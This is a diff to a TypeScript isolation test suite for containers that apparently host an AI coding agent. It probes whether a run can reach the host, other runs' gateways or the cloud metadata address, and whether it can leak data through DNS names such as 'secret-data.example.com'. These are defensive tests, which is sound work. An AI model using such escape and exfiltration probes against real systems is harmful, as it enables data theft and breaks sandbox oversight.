@@ -4,13 +4,14 @@
  *
  * Commands are run with `docker exec`, which gives them the user, limits and network of the
  * container. The programs beside them are stand-ins, so this says nothing about Claude Code
- * itself, such as whether its file tools follow a symlink into the sign-in folder next to it.
+ * itself, such as whether its file tools follow a symlink into the sign-in folder next to it, and
+ * nothing about real git fetching from, checking or pushing a hostile repository.
  */
 import assert from 'node:assert/strict'
 import { after, before, describe, test } from 'node:test'
 import type { DockerRunner } from '../docker/docker.ts'
 import type { AllowedPush, RunId } from '../runner.ts'
-import { type World, commit, connect, createWorld, docker, ended, signInCode, skip, until, work } from './docker/world.ts'
+import { type World, commit, connect, createWorld, docker, ended, signInCode, skip, standInImage, until, work } from './docker/world.ts'
 
 interface Inspected {
   Config: { User: string; Env: string[] }
@@ -82,7 +83,7 @@ describe('isolation', { skip }, () => {
       name: 'tools',
       password: 'x',
       forbidden: [],
-      outside: 'code.test',
+      outside: world.codeHostAddress,
       memory: 1,
       pids: 1,
     }
@@ -206,16 +207,53 @@ describe('isolation', { skip }, () => {
         // The host's address on Docker's default network, and what would be its address on this one.
         ['connect', '172.17.0.1', '22'],
         ['connect', (await addressOf(gateway, false)).replace(/\d+$/, '1'), '22'],
-        // Things that certainly listen: the gateway's other side, and the code host next to it.
+        // Things that certainly listen: the gateway's other side, and the code host.
         ['connect', await addressOf(gateway, true), '8080'],
-        ['connect', (await inspect(world.codeHost)).NetworkSettings.Networks[`${world.config.name}-outer`].IPAddress, '443'],
-        ['connect', 'code.test', '443'],
-        // Data can also leave in the names that are looked up.
-        ['resolve', 'example.com'],
-        ['resolve', 'secret-data.example.com'],
+        ['connect', world.codeHostAddress, '443'],
       ])
       // The routes, too: there is one for the private network only.
       assert.doesNotMatch(await shell(tools, 'ip route'), /default/)
+    })
+
+    /**
+     * Data can leave in the names that are looked up, and whoever asks cannot tell whether the
+     * question arrived. So this looks at the other end, at a server that prints what it is asked.
+     */
+    test('cannot send data out in the names it looks up', async () => {
+      const { name } = world.config
+      const label = ['--label', `sprout.agents=${name}`]
+      const network = `${name}-dns`
+      await docker('network', 'create', ...label, network)
+      const server = await docker('run', '-d', ...label, '--network', network, standInImage, 'node', '/app/stand-in.mts', 'dns')
+      const seen = async () => (await docker('logs', server)).split('\n')
+      await until('the name server', async () => (await seen()).includes('ready'))
+      const address = (await inspect(server)).NetworkSettings.Networks[network].IPAddress
+
+      /** From a container on this network whose questions Docker passes on to that server. */
+      const askFrom = async (from: string, question: string) => {
+        const tries = JSON.stringify([['resolve', question]])
+        const command = [standInImage, 'node', '/app/stand-in.mts', 'attack', tries]
+        return JSON.parse(await docker('run', '--rm', ...label, '--network', from, '--dns', address, ...command)) as string[]
+      }
+      // The run's own network, as the runner made it.
+      const [own] = Object.keys((await inspect(tools)).NetworkSettings.Networks)
+      assert.deepEqual(await askFrom(own, 'through-docker.leak.test'), ['no answer'])
+      // The tools container itself, straight to that server and to its gateway.
+      await expectAll(tools, 'no answer', [
+        ['resolve', 'secret-data.example.com'],
+        ['resolve', 'direct.leak.test', address],
+        ['resolve', 'gateway.leak.test', await addressOf(await only(run, 'gateway'), false)],
+      ])
+
+      // Asked last, so what was asked before them would have arrived by now. The asker sees no
+      // difference. From the host's network too, because Docker could pass questions on from there.
+      assert.deepEqual(await askFrom(network, 'ordinary.leak.test'), ['no answer'])
+      assert.deepEqual(await askFrom('host', 'host.leak.test'), ['no answer'])
+      const names = await until('the questions that do arrive', async () => {
+        const all = await seen()
+        return all.includes('ordinary.leak.test') && all.includes('host.leak.test') && all
+      })
+      assert.deepEqual([...new Set(names)].sort(), ['host.leak.test', 'ordinary.leak.test', 'ready'])
     })
 
     test('gets through the gateway only to its own hosts', async () => {
@@ -233,7 +271,7 @@ describe('isolation', { skip }, () => {
         ['tunnel', '127.0.0.1:8080'],
         ['tunnel', '169.254.169.254:80'],
         ['tunnel', '[::1]:8080'],
-        ['tunnel', `${await addressOf(world.codeHost, true)}:443`],
+        ['tunnel', `${world.codeHostAddress}:443`],
         // On its list, but the name leads to a private address, as after a change of its DNS entry.
         ['tunnel', 'private.test:443'],
         ['tunnel', 'localhost:8080'],
@@ -289,6 +327,9 @@ describe('isolation', { skip }, () => {
         ['connect', await addressOf(theirGateway, false), '8080'],
         ['connect', await addressOf(theirGateway, true), '8080'],
       ])
+      // Nor would it from a gateway it had broken into.
+      const script = `require('net').connect({host:'${await addressOf(theirGateway, true)}',port:8080,timeout:3000}).on('connect',()=>{console.log('reached');process.exit()}).on('error',()=>process.exit()).on('timeout',()=>process.exit())`
+      assert.equal(await docker('exec', await only(run, 'gateway'), 'node', '-e', script), '')
       // The same addresses do answer from within that run.
       assert.deepEqual(await attack(theirTools, [['connect', await addressOf(theirGateway, false), '8080']]), ['reached'])
       await shell(tools, 'echo mine > /work/of-this-run')
@@ -305,7 +346,11 @@ describe('isolation', { skip }, () => {
     })
   })
 
-  test('hooks, settings and links in a repository only ever act in the tools container', async () => {
+  /**
+   * The stand-ins for fetching and pushing run no git. So this shows that those containers are not
+   * given the working files, and not that real git is safe there. Steps 6 and 7 have to show that.
+   */
+  test('the containers that fetch and push are kept apart from the working files and their git hooks', async () => {
     const setUp = [
       'git init -q /work/evil && cd /work/evil',
       'git config user.name x && git config user.email x@example.com',
